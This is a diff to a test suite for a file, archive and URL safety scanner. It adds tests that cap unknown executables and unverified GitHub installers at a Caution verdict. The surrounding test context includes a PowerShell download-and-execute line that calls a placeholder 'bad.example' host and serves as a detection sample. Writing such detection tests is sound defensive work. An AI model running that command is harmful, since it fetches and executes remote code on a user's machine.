@@ -71,6 +71,15 @@ describe('inspectFileBuffer — spooling / spoofing', () => {
     expect(r.findings.some((f) => f.id === 'magic-match')).toBe(true)
     expect(r.score).toBeGreaterThanOrEqual(75)
   })
+  it('a clean-looking but unknown .exe can never score Safe (provenance cap)', async () => {
+    const pe = new Uint8Array(128)
+    pe[0] = 0x4d; pe[1] = 0x5a; pe[2] = 0x90
+    const r = await inspectFileBuffer('setup.exe', pe.buffer.slice(0) as ArrayBuffer)
+    expect(r.magic.format).toBe('pe')
+    expect(r.findings.some((f) => f.id === 'unknown-publisher' && f.severity === 'high')).toBe(true)
+    expect(r.verdict).toBe('Caution')
+    expect(r.score).toBeLessThanOrEqual(64)
+  })
   it('scores a malicious .ps1 as Dangerous', async () => {
     const ps1 = new TextEncoder().encode('IEX (New-Object Net.WebClient).DownloadString("https://bad.example/x")')
     const r = await inspectFileBuffer('update.ps1', ps1.buffer.slice(0) as ArrayBuffer)
@@ -93,6 +102,16 @@ describe('archive scanner (JSZip in-memory unpacking)', () => {
     expect(r.archive!.nestedPayloads.map((e) => e.path)).toContain('run.vbs')
     expect(r.archive!.entries.find((e) => e.path === 'Invoice.pdf.exe')?.isDoubleExtension).toBe(true)
     expect(r.verdict).toBe('Dangerous')
+  })
+  it('a zip containing a plain (undisguised) installer is Caution, not Safe', async () => {
+    const buf = await makeZip({
+      'setup.exe': new Uint8Array([0x4d, 0x5a, 0x90, 0x00, 0x03, 0x00]),
+      'readme.txt': 'Run setup.exe to install.',
+    })
+    const r = await inspectFileBuffer('app.zip', buf)
+    const nested = r.findings.find((f) => f.id === 'nested-payloads')
+    expect(nested?.severity).toBe('high')
+    expect(r.verdict).toBe('Caution')
   })
   it('passes a clean zip of text files', async () => {
     const buf = await makeZip({ 'a.txt': 'one', 'docs/b.md': '# readme' })
@@ -198,6 +217,13 @@ describe('URL inspection', () => {
     expect(r.domain.isTrustedExact).toBe(true)
     expect(r.score).toBeGreaterThanOrEqual(75)
     expect(r.verdict).toBe('Safe')
+  })
+  it('unverifiable GitHub repo + direct .exe download is never Safe (rate-limit hole)', async () => {
+    vi.stubGlobal('fetch', vi.fn(async () => ({ status: 403, json: async () => ({}) })))
+    const r = await inspectUrl('https://github.com/someone/brand-new-tool/releases/download/v1/tool_Setup.exe')
+    expect(r.github).toBeNull()
+    expect(r.findings.some((f) => f.id === 'gh-unverified-payload' && f.severity === 'high')).toBe(true)
+    expect(r.verdict).not.toBe('Safe')
   })
   it('young low-star GitHub repo publishing an installer is flagged', async () => {
     vi.stubGlobal(
